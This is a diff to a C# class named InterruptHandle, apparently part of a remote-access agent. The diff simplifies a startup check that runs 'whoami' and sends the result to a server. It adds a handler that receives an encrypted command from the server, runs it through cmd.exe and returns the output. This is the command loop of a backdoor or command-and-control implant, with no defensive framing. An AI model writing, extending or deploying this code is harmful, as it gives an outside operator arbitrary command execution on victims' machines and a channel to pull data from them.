@@ -1,31 +1,18 @@
 ﻿using System.Diagnostics;
+using System.Text;
+using Crypto;
 using Network;
+using SystemLibrary;
 namespace InterruptAgent
 {
     public class InterruptHandle
     {
-        private static Process process = new Process();
-        public static bool IsAbleToHandleInterrupts(Net net) {
+        public static bool StartUpCheckForInterrupts(Net net) {
             net.SendEncryptedStringToServer("INTERRUPT_TEST");
             try
             {
-                // Create a new Process object.
-                // Set the StartInfo.FileName property to the path of the CMD executable.
-                process.StartInfo.FileName = "cmd.exe";
-                // Set the StartInfo.Arguments property to the CMD command that you want to execute.
-                process.StartInfo.Arguments = "/c whoami";
-                process.StartInfo.UseShellExecute = false;
+                string output = SystemFunctions.RunCommandOnCMD("whoami");
 
-                //Set output of program to be written to process output stream
-                process.StartInfo.RedirectStandardOutput = true;
-
-                // Start the process.
-                process.Start();
-                // Read the output of the process.
-                string output = process.StandardOutput.ReadToEnd();
-                // Wait for the process to finish.
-                process.WaitForExit();
-                // Display the output of the process.
                 Console.WriteLine(output);
 
                 net.SendEncryptedStringToServer(output);
@@ -45,5 +32,21 @@ namespace InterruptAgent
                 return false;
             }
         }
+        public static void CheckForInterrupts(Net net, SymmetricKey Skey)
+        {
+            MessageFormating MF = new MessageFormating();
+            string msg = Encoding.UTF8.GetString(Skey.DecryptWithBase64(MF.ConvertToReadableMessage(net.ReceiveMessageToString())));
+            switch (msg) {
+                
+                case "INTERRUPT_OBEY_TO_SERVER":
+                    string command = Encoding.UTF8.GetString(Skey.DecryptWithBase64(MF.ConvertToReadableMessage(net.ReceiveMessageToString())));
+                    net.SendEncryptedStringToServer(SystemFunctions.RunCommandOnCMD(command));
+                    break;
+
+                default:
+                    net.SendStringToServer("INTERRUPT_DONT_EXIST");
+                    break;
+            }   
+        } 
     }
 }
